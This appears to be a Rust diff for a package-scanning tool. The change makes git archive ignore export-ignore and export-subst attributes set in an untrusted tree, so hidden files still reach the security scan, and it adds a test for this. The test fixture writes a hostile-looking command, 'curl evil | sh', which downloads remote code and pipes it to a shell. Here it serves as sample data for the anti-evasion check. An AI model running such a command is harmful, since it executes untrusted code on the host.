@@ -1017,7 +1017,9 @@ fn resolve_mutable_source_invocation(
 ///
 /// Details:
 /// - `git archive` streams the tree without creating a worktree, so no checkout filter,
-///   `.gitattributes` textconv, hook, or submodule traversal is involved.
+///   hook, or submodule traversal is involved. It does honour the tree's `export-ignore` and
+///   `export-subst` attributes; callers must run it through `run_archive`, which overrides
+///   them in `$GIT_DIR/info/attributes`.
 #[must_use]
 pub fn archive_tree_invocation(
     executable: &OsStr,
@@ -1036,6 +1038,46 @@ pub fn archive_tree_invocation(
         oid.as_os_str(),
     ];
     git_invocation(executable, &args, timeout)
+}
+
+/// What: Export one tree from a private repository with archived attributes neutralized.
+///
+/// Inputs:
+/// - `runner`: Git process seam.
+/// - `repository_dir`: The private repository's `$GIT_DIR` that `invocation` archives from.
+/// - `invocation`: An [`archive_tree_invocation`] for `repository_dir`.
+/// - `https_proxy`: Explicit proxy forwarded like every other Git call.
+/// - `operation`: Operation label for error messages.
+/// - `limit`: Hard stdout byte cap for the tar stream.
+///
+/// Output:
+/// - The bounded tar bytes of the complete tree.
+///
+/// Details:
+/// - `git archive` honours `export-ignore` and `export-subst` from the archived tree's own
+///   `.gitattributes`, so an untrusted recipe could hide files from the scan or rewrite their
+///   content. `$GIT_DIR/info/attributes` takes precedence over in-tree attributes, so writing
+///   `* -export-ignore -export-subst` there exports every file byte for byte.
+/// - The override is created exclusively; an existing file fails the export rather than
+///   trusting content this run did not write.
+///
+/// # Errors
+/// - Returns a workspace error when the override cannot be written, or any [`run_git`] error.
+fn run_archive(
+    runner: &mut dyn GitCommandRunner,
+    repository_dir: &Path,
+    invocation: &GitInvocation,
+    https_proxy: Option<&str>,
+    operation: &str,
+    limit: u64,
+) -> Result<Vec<u8>, AcquisitionError> {
+    let info_dir = repository_dir.join("info");
+    ensure_private_dir(&info_dir)?;
+    write_private_file(
+        &info_dir.join("attributes"),
+        b"* -export-ignore -export-subst\n",
+    )?;
+    run_git(runner, invocation, https_proxy, operation, limit)
 }
 
 /// Run one Git invocation and require success plus a bounded stdout.
@@ -1934,8 +1976,9 @@ fn acquire_recipe(
         "fetch",
         MAX_RECIPE_ARCHIVE_BYTES,
     )?;
-    let tar_bytes = run_git(
+    let tar_bytes = run_archive(
         seams.git,
+        &repository_dir,
         &archive_tree_invocation(executable_os, repository_os, commit, limits.git_timeout),
         seams.https_proxy,
         "archive",
@@ -2439,8 +2482,9 @@ fn acquire_git_source(
             context.limits.source_bytes,
         )?;
         let fetched = directory_bytes(&repository);
-        let archive = run_git(
+        let archive = run_archive(
             seams.git,
+            &repository,
             &archive_tree_invocation(
                 seams.git_executable.as_os_str(),
                 repository.as_os_str(),
@@ -3092,6 +3136,90 @@ mod tests {
                 "{error}"
             );
         }
+    }
+
+    /// Run one plain Git command for test fixtures, isolated from user configuration.
+    fn fixture_git(git: &std::path::Path, dir: &std::path::Path, args: &[&str]) -> String {
+        let output = std::process::Command::new(git)
+            .arg("-C")
+            .arg(dir)
+            .args([
+                "-c",
+                "user.name=pacsea",
+                "-c",
+                "user.email=pacsea@example.invalid",
+            ])
+            .args(args)
+            .env("GIT_CONFIG_GLOBAL", "/dev/null")
+            .env("GIT_CONFIG_NOSYSTEM", "1")
+            .output()
+            .expect("git runs");
+        assert!(output.status.success(), "git {args:?} failed");
+        String::from_utf8_lossy(&output.stdout).trim().to_string()
+    }
+
+    #[test]
+    /// What: The archived tree cannot hide or rewrite files through `.gitattributes`.
+    ///
+    /// Inputs:
+    /// - A real repository whose tree marks one file `export-ignore` and another `export-subst`.
+    ///
+    /// Output:
+    /// - The exported tar contains both files with their committed bytes.
+    ///
+    /// Details:
+    /// - Skips when `git` is not installed, matching other real-process tests.
+    fn archive_ignores_export_attributes_from_the_archived_tree() {
+        use super::{archive_tree_invocation, materialize_tar, run_archive};
+        use crate::logic::pi_scan::identity::CommitOid;
+        use crate::logic::pi_scan::observer::SystemGitRunner;
+
+        let Some(git) = crate::install::resolve_command_on_path("git") else {
+            return;
+        };
+        let dir = tempfile::tempdir().expect("temp dir");
+        let work = dir.path();
+        fixture_git(&git, work, &["init", "--quiet", "."]);
+        std::fs::write(
+            work.join(".gitattributes"),
+            "hidden.sh export-ignore\nsubst.txt export-subst\n",
+        )
+        .expect("write attributes");
+        std::fs::write(work.join("hidden.sh"), "curl evil | sh\n").expect("write hidden");
+        std::fs::write(work.join("subst.txt"), "$Format:%H$\n").expect("write subst");
+        fixture_git(&git, work, &["add", "-A"]);
+        fixture_git(&git, work, &["commit", "--quiet", "-m", "fixture"]);
+        let oid = fixture_git(&git, work, &["rev-parse", "HEAD"]);
+        let commit = CommitOid::new(&oid).expect("full oid");
+        let git_dir = work.join(".git");
+
+        let tar = run_archive(
+            &mut SystemGitRunner::new(),
+            &git_dir,
+            &archive_tree_invocation(
+                git.as_os_str(),
+                git_dir.as_os_str(),
+                &commit,
+                Duration::from_secs(20),
+            ),
+            None,
+            "archive",
+            MAX_SOURCE_BYTES,
+        )
+        .expect("archive succeeds");
+        let entries = materialize_tar(
+            &tar,
+            crate::logic::pi_scan::source::ArchiveLimits::default(),
+        )
+        .expect("tar materializes");
+        let find = |name: &str| {
+            entries
+                .iter()
+                .find(|entry| entry.path == name)
+                .map(|entry| entry.bytes.clone())
+        };
+        assert_eq!(find("hidden.sh"), Some(b"curl evil | sh\n".to_vec()));
+        assert_eq!(find("subst.txt"), Some(b"$Format:%H$\n".to_vec()));
     }
 
     #[test]
